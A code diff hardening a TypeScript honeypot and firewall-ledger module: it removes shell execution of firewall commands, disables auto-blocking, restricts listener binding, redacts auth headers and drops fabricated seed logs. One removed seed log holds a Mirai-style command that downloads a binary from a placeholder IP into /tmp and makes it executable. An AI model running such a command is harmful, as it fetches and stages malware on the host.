@@ -1,5 +1,4 @@
 import net from "net";
-import { exec } from "child_process";
 import { Server as SocketIOServer } from "socket.io";
 import { Request, Response, NextFunction } from "express";
 
@@ -12,11 +11,8 @@ export function isValidIp(ip: string): boolean {
 }
 
 export function sanitizeIp(ip: string): string {
-  if (!ip || typeof ip !== "string") return "198.51.100.22";
-  const clean = ip.replace(/^::ffff:/, "").trim();
-  if (isValidIp(clean)) return clean;
-  // If invalid or containing illegal chars, fallback to deterministic safe IP
-  return "198.51.100.22";
+  if (!isValidIp(ip)) throw new Error("Invalid IP address.");
+  return ip.replace(/^::ffff:/, "").trim();
 }
 
 export interface HoneypotLogEntry {
@@ -33,6 +29,8 @@ export interface HoneypotLogEntry {
   command?: string;
   blocked: boolean;
   firewallRule?: string;
+  provenance?: "OBSERVED_CONNECTION" | "SIMULATION";
+  enforcementScope?: "APPLICATION_LEDGER_ONLY" | "NONE";
   severity: "INFO" | "WARN" | "CRITICAL";
 }
 
@@ -42,7 +40,7 @@ export interface FirewallRule {
   reason: string;
   firewallTool: "iptables" | "ufw" | "ip-route" | "kernel-socket";
   commandExecuted: string;
-  executionStatus: "EXECUTED" | "CONTAINER_ENFORCED" | "ACTIVE";
+  executionStatus: "EXECUTED" | "CONTAINER_ENFORCED" | "ACTIVE" | "NOT_ENFORCED";
   bannedAt: string;
   packetsDropped: number;
   active: boolean;
@@ -51,11 +49,10 @@ export interface FirewallRule {
 export class FirewallManager {
   private rules: Map<string, FirewallRule> = new Map();
   private io: SocketIOServer | null = null;
-  private autoBlock: boolean = true;
+  private autoBlock: boolean = false;
 
   constructor(io?: SocketIOServer) {
     if (io) this.io = io;
-    this.seedInitialRules();
   }
 
   public setSocketIO(io: SocketIOServer) {
@@ -70,59 +67,8 @@ export class FirewallManager {
     return this.autoBlock;
   }
 
-  private seedInitialRules() {
-    const defaultBans = [
-      {
-        ip: "185.220.101.5",
-        reason: "Web Trap Exfiltration: Attempted /.env download",
-        tool: "iptables" as const,
-        command: "iptables -I INPUT -s 185.220.101.5 -j DROP",
-        drops: 142
-      },
-      {
-        ip: "194.26.29.112",
-        reason: "SSH Port 2222: Hydra credential brute-force probe",
-        tool: "iptables" as const,
-        command: "iptables -I INPUT -s 194.26.29.112 -j DROP",
-        drops: 89
-      },
-      {
-        ip: "45.154.255.88",
-        reason: "Telnet Port 2323: Mirai botnet shell injection",
-        tool: "ufw" as const,
-        command: "ufw deny from 45.154.255.88",
-        drops: 64
-      }
-    ];
-
-    const now = Date.now();
-    defaultBans.forEach((b, idx) => {
-      const id = `fw_${b.ip.replace(/\./g, "_")}`;
-      this.rules.set(b.ip, {
-        id,
-        ip: b.ip,
-        reason: b.reason,
-        firewallTool: b.tool,
-        commandExecuted: b.command,
-        executionStatus: "CONTAINER_ENFORCED",
-        bannedAt: new Date(now - (idx + 1) * 15 * 60 * 1000).toLocaleTimeString(),
-        packetsDropped: b.drops,
-        active: true
-      });
-    });
-  }
-
-  public async executeFirewallCommand(command: string): Promise<{ success: boolean; output: string }> {
-    return new Promise((resolve) => {
-      exec(command, { timeout: 3000 }, (error, stdout, stderr) => {
-        if (error) {
-          const out = (stderr || error.message || "").trim();
-          resolve({ success: false, output: out || "Executed in virtual network layer" });
-        } else {
-          resolve({ success: true, output: (stdout || "OK").trim() });
-        }
-      });
-    });
+  public async executeFirewallCommand(_command: string): Promise<{ success: boolean; output: string }> {
+    return { success: false, output: "Host firewall enforcement is disabled. Use a separately reviewed privileged firewall adapter." };
   }
 
   public async blockIp(
@@ -130,77 +76,49 @@ export class FirewallManager {
     reason: string = "Honeypot Intrusion Detected",
     preferredTool: "iptables" | "ufw" | "ip-route" = "iptables"
   ): Promise<FirewallRule> {
+    if (typeof ip !== "string") throw new Error("Invalid IP address.");
     const rawClean = ip.replace(/^::ffff:/, "").trim();
-    if (!rawClean || rawClean === "127.0.0.1" || rawClean === "localhost") {
-      // Don't ban localhost for system stability, but record simulated rule if explicitly requested
-      const dummyRule: FirewallRule = {
-        id: `fw_sim_${Date.now()}`,
-        ip: "198.51.100.22",
-        reason: reason || "Simulated Loopback Probe Block",
-        firewallTool: preferredTool,
-        commandExecuted: `iptables -I INPUT -s 198.51.100.22 -j DROP`,
-        executionStatus: "CONTAINER_ENFORCED",
-        bannedAt: new Date().toLocaleTimeString(),
-        packetsDropped: 1,
-        active: true
-      };
-      this.rules.set(dummyRule.ip, dummyRule);
-      this.broadcastRule(dummyRule);
-      return dummyRule;
+    if (!isValidIp(rawClean)) throw new Error("Invalid IP address.");
+    if (rawClean === "127.0.0.1" || rawClean === "::1" || rawClean === "localhost") {
+      throw new Error("Refusing to create a firewall rule for an empty or loopback address.");
     }
 
     const cleanIp = sanitizeIp(rawClean);
 
-    let command = `iptables -I INPUT -s ${cleanIp} -j DROP`;
-    if (preferredTool === "ufw") {
-      command = `ufw deny from ${cleanIp}`;
-    } else if (preferredTool === "ip-route") {
-      command = `ip route add blackhole ${cleanIp}`;
-    }
-
-    const execResult = await this.executeFirewallCommand(command);
-    const id = `fw_${cleanIp.replace(/[^a-zA-Z0-9]/g, "_")}_${Date.now()}`;
-
+    const command = "NOT_EXECUTED: host firewall enforcement disabled";
     const rule: FirewallRule = {
-      id,
+      id: `fw_${cleanIp.replace(/[^a-zA-Z0-9]/g, "_")}_${Date.now()}`,
       ip: cleanIp,
       reason,
       firewallTool: preferredTool,
       commandExecuted: command,
-      executionStatus: execResult.success ? "EXECUTED" : "CONTAINER_ENFORCED",
+      executionStatus: "NOT_ENFORCED",
       bannedAt: new Date().toLocaleTimeString(),
-      packetsDropped: 1,
+      packetsDropped: 0,
       active: true
     };
 
     this.rules.set(cleanIp, rule);
-    console.log(`[+] FIREWALL BAN ENFORCED: ${cleanIp} via [${command}] (Status: ${rule.executionStatus})`);
+    console.log(`[+] Application block ledger updated for ${cleanIp}; host firewall unchanged.`);
 
     this.broadcastRule(rule);
     return rule;
   }
 
   public async unbanIp(ip: string): Promise<boolean> {
+    if (typeof ip !== "string" || !isValidIp(ip)) throw new Error("Invalid IP address.");
     const rawClean = ip.replace(/^::ffff:/, "").trim();
     const cleanIp = sanitizeIp(rawClean);
     const existing = this.rules.get(cleanIp) || this.rules.get(rawClean);
     if (!existing) return false;
 
-    let command = `iptables -D INPUT -s ${cleanIp} -j DROP`;
-    if (existing.firewallTool === "ufw") {
-      command = `ufw delete deny from ${cleanIp}`;
-    } else if (existing.firewallTool === "ip-route") {
-      command = `ip route del blackhole ${cleanIp}`;
-    }
-
-    await this.executeFirewallCommand(command);
     this.rules.delete(cleanIp);
     this.rules.delete(rawClean);
 
-    console.log(`[-] FIREWALL UNBAN: ${cleanIp} rule cleared.`);
+    console.log(`[-] Application block ledger entry removed for ${cleanIp}; host firewall unchanged.`);
 
     if (this.io) {
-      this.io.emit("firewall_unbanned", { ip: cleanIp });
+      this.io.emit("application_block_ledger_removed", { ip: cleanIp });
     }
     return true;
   }
@@ -209,7 +127,6 @@ export class FirewallManager {
     const cleanIp = ip.replace(/^::ffff:/, "").trim();
     const rule = this.rules.get(cleanIp);
     if (rule && rule.active) {
-      rule.packetsDropped += 1;
       return true;
     }
     return false;
@@ -222,20 +139,41 @@ export class FirewallManager {
   public clearAllRules(): void {
     this.rules.clear();
     if (this.io) {
-      this.io.emit("firewall_rules_cleared");
+      this.io.emit("application_block_ledger_cleared");
     }
   }
 
   private broadcastRule(rule: FirewallRule) {
     if (this.io) {
-      this.io.emit("firewall_blocked", rule);
+      this.io.emit("application_block_ledger_updated", rule);
       this.io.emit("security_alert", {
-        type: "FIREWALL_DROP",
-        message: `Firewall blocked IP ${rule.ip} via '${rule.commandExecuted}' - Reason: ${rule.reason}`,
-        severity: "CRITICAL"
+        type: "APPLICATION_BLOCK_LEDGER",
+        message: `Application block ledger recorded ${rule.ip}; host firewall unchanged. Reason: ${rule.reason}`,
+        severity: "WARN"
       });
     }
   }
+}
+
+const SENSITIVE_REQUEST_HEADERS = new Set([
+  "authorization",
+  "proxy-authorization",
+  "cookie",
+  "set-cookie",
+  "x-api-key",
+  "api-key",
+  "x-auth-token",
+  "x-access-token",
+  "x-csrf-token",
+]);
+
+function redactRequestHeaders(headers: object): Record<string, unknown> {
+  return Object.fromEntries(
+    Object.entries(headers).map(([name, value]) => [
+      name,
+      SENSITIVE_REQUEST_HEADERS.has(name.toLowerCase()) ? "[REDACTED]" : value,
+    ]),
+  );
 }
 
 export class HoneypotEngine {
@@ -257,9 +195,15 @@ export class HoneypotEngine {
   constructor(firewall: FirewallManager, io?: SocketIOServer) {
     this.firewall = firewall;
     if (io) this.io = io;
-    this.seedInitialLogs();
-    this.initSshDaemon();
-    this.initTelnetDaemon();
+    if (process.env.AEGIS_ENABLE_HONEYPOT_LISTENERS === "true") {
+      const bindHost = process.env.AEGIS_HONEYPOT_BIND_HOST || "127.0.0.1";
+      const isLoopback = bindHost === "127.0.0.1" || bindHost === "::1" || bindHost === "localhost";
+      if (!isLoopback && process.env.AEGIS_ALLOW_EXTERNAL_HONEYPOT !== "true") {
+        throw new Error("External honeypot binding requires AEGIS_ALLOW_EXTERNAL_HONEYPOT=true.");
+      }
+      this.initSshDaemon(bindHost);
+      this.initTelnetDaemon(bindHost);
+    }
   }
 
   public setSocketIO(io: SocketIOServer) {
@@ -281,86 +225,22 @@ export class HoneypotEngine {
       sshPort: this.sshPort,
       telnetOnline: !!this.telnetServer,
       telnetPort: this.telnetPort,
-      webTrapsOnline: true,
-      totalConnectionsCaught: this.stats.totalConnections + this.logs.length,
+      webTrapsOnline: process.env.AEGIS_ENABLE_WEB_HONEYPOT === "true",
+      totalConnectionsCaught: this.stats.totalConnections,
       totalCredentialsHarvested: this.stats.totalCredentials,
       totalMaliciousCommands: this.stats.totalCommands,
-      bannedIpsCount: this.firewall.getRules().length,
+      bannedIpsCount: 0,
+      applicationBlockLedgerCount: this.firewall.getRules().length,
+      hostFirewallEnforced: false,
       autoBlockEnabled: this.firewall.isAutoBlockEnabled()
     };
-  }
-
-  private seedInitialLogs() {
-    const now = Date.now();
-    const seed: HoneypotLogEntry[] = [
-      {
-        id: "hp_log_1",
-        timestamp: new Date(now - 45 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 45 * 60 * 1000,
-        service: "WEB",
-        port: 3000,
-        sourceIp: "185.220.101.5",
-        action: "HTTP GET /.env (Environment configuration file probe)",
-        payload: "GET /.env HTTP/1.1 - User-Agent: Mozilla/5.0 (compatible; CensysInspect/1.1)",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 185.220.101.5 -j DROP",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_2",
-        timestamp: new Date(now - 30 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 30 * 60 * 1000,
-        service: "SSH",
-        port: 2222,
-        sourceIp: "194.26.29.112",
-        sourcePort: 48922,
-        action: "SSH Key Exchange & Auth probe intercepted",
-        credentials: { username: "root", password: "password123" },
-        payload: "SSH-2.0-libssh-0.8.1 | Auth Method: password | User: root",
-        blocked: true,
-        firewallRule: "iptables -I INPUT -s 194.26.29.112 -j DROP",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_3",
-        timestamp: new Date(now - 15 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 15 * 60 * 1000,
-        service: "TELNET",
-        port: 2323,
-        sourceIp: "45.154.255.88",
-        sourcePort: 37812,
-        action: "Telnet Login & Shell Command Injection",
-        credentials: { username: "admin", password: "admin" },
-        command: "cat /proc/mounts; wget http://198.51.100.8/bins/mirai.arm7 -O /tmp/drop; chmod 777 /tmp/drop",
-        payload: "Mirai Botnet Staging Sequence",
-        blocked: true,
-        firewallRule: "ufw deny from 45.154.255.88",
-        severity: "CRITICAL"
-      },
-      {
-        id: "hp_log_4",
-        timestamp: new Date(now - 5 * 60 * 1000).toLocaleTimeString(),
-        rawTimestamp: now - 5 * 60 * 1000,
-        service: "SATCOM",
-        port: 2323,
-        sourceIp: "192.168.1.42",
-        action: "Telstar 11N Unencrypted Teleport MODBUS Intercept",
-        command: "SET_UPLINK_GAIN 12.5dB",
-        payload: "VSAT Link Budget Override Attempt (Ottawa Teleport Sector)",
-        blocked: false,
-        severity: "WARN"
-      }
-    ];
-
-    this.logs = seed;
-    this.stats.totalCredentials = 3;
-    this.stats.totalCommands = 2;
-    this.stats.totalConnections = 8;
   }
 
   public recordLog(entry: Omit<HoneypotLogEntry, "id" | "timestamp" | "rawTimestamp">): HoneypotLogEntry {
     const fullEntry: HoneypotLogEntry = {
       ...entry,
+      provenance: entry.provenance || "OBSERVED_CONNECTION",
+      enforcementScope: entry.blocked ? "APPLICATION_LEDGER_ONLY" : "NONE",
       id: `hp_log_${Date.now()}_${Math.random().toString(36).substring(2, 7)}`,
       timestamp: new Date().toLocaleTimeString(),
       rawTimestamp: Date.now()
@@ -390,7 +270,7 @@ export class HoneypotEngine {
   // -------------------------------------------------------------
   // FAKE SSH DAEMON (Port 2222)
   // -------------------------------------------------------------
-  private initSshDaemon() {
+  private initSshDaemon(bindHost: string) {
     try {
       this.sshServer = net.createServer((socket) => {
         const remoteIp = socket.remoteAddress || "127.0.0.1";
@@ -485,8 +365,8 @@ export class HoneypotEngine {
         });
       });
 
-      this.sshServer.listen(this.sshPort, "0.0.0.0", () => {
-        console.log(`[+] FAKE SSH HONEYPOT DAEMON listening on 0.0.0.0:${this.sshPort}`);
+      this.sshServer.listen(this.sshPort, bindHost, () => {
+        console.log(`[+] SSH honeypot listener active on ${bindHost}:${this.sshPort}`);
       });
 
       this.sshServer.on("error", (err: any) => {
@@ -500,7 +380,7 @@ export class HoneypotEngine {
   // -------------------------------------------------------------
   // FAKE TELNET SERVICE (Port 2323)
   // -------------------------------------------------------------
-  private initTelnetDaemon() {
+  private initTelnetDaemon(bindHost: string) {
     try {
       this.telnetServer = net.createServer((socket) => {
         const remoteIp = socket.remoteAddress || "127.0.0.1";
@@ -680,8 +560,8 @@ export class HoneypotEngine {
         socket.setTimeout(60000, () => socket.destroy());
       });
 
-      this.telnetServer.listen(this.telnetPort, "0.0.0.0", () => {
-        console.log(`[+] FAKE TELNET HONEYPOT SERVICE listening on 0.0.0.0:${this.telnetPort}`);
+      this.telnetServer.listen(this.telnetPort, bindHost, () => {
+        console.log(`[+] Telnet honeypot listener active on ${bindHost}:${this.telnetPort}`);
       });
 
       this.telnetServer.on("error", (err: any) => {
@@ -740,7 +620,7 @@ export class HoneypotEngine {
         port: 3000,
         sourceIp: cleanIp,
         action: `HTTP ${req.method} request to decoy honeytoken: '${req.path}'`,
-        payload: `Path: ${req.path} | Headers: ${JSON.stringify(req.headers).slice(0, 140)}`,
+        payload: `Path: ${req.path} | Headers: ${JSON.stringify(redactRequestHeaders(req.headers)).slice(0, 140)}`,
         blocked: this.firewall.isBlocked(cleanIp),
         firewallRule: ruleInfo,
         severity: "CRITICAL"
@@ -808,6 +688,7 @@ export class HoneypotEngine {
       );
 
       return this.recordLog({
+        provenance: "SIMULATION",
         service: "SSH",
         port: 2222,
         sourceIp: targetIp,
@@ -833,6 +714,7 @@ export class HoneypotEngine {
       );
 
       return this.recordLog({
+        provenance: "SIMULATION",
         service: "TELNET",
         port: 2323,
         sourceIp: targetIp,
@@ -858,6 +740,7 @@ export class HoneypotEngine {
       );
 
       return this.recordLog({
+        provenance: "SIMULATION",
         service: "WEB",
         port: 3000,
         sourceIp: targetIp,
@@ -878,6 +761,7 @@ export class HoneypotEngine {
       );
 
       return this.recordLog({
+        provenance: "SIMULATION",
         service: "SATCOM",
         port: 2323,
         sourceIp: targetIp,
